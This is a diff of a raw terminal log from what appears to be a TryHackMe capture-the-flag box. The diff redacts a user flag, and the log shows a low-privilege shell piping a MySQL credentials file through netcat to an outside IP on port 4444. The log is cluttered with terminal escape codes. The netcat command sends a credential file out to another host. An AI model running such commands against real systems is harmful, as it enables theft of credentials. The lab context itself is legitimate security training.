@@ -30,7 +30,7 @@ www-data@THM-Chal:/home/itguy$ [Kwww-data@THM-Chal:/home/itguy$ [K[?200
 Documents  Music      Public	Videos	   examples.desktop  user.txt
 www-data@THM-Chal:/home/itguy$ [Kwww-data@THM-Chal:/home/itguy$ [K[?2004hwww-data@THM-Chal:/home/itguy$ cat user.txt[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcat user.txt
 [Kcat user.txt
-[KTHM{63e5bce9271952aad1113b6f1ac28a07}
+[KTHM{REDACTED}
 www-data@THM-Chal:/home/itguy$ [Kwww-data@THM-Chal:/home/itguy$ [K[?2004hwww-data@THM-Chal:/home/itguy$ dd if [K=[7mmysql_login.txt[27mmysql_login.txt status=progress | nc 10.8.6user.txt[K[K[K[K[K[K[K[K1.245 4444[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hdd if=mysql_login.txt status=progress | nc 10.8.61.245 4444
 [Kdd if=mysql_login.txt status=progress | nc 10.<uy$ dd if=mysql_login.txt status=progress | nc 10.8                         .61.245 4444
 [K0+1 records in
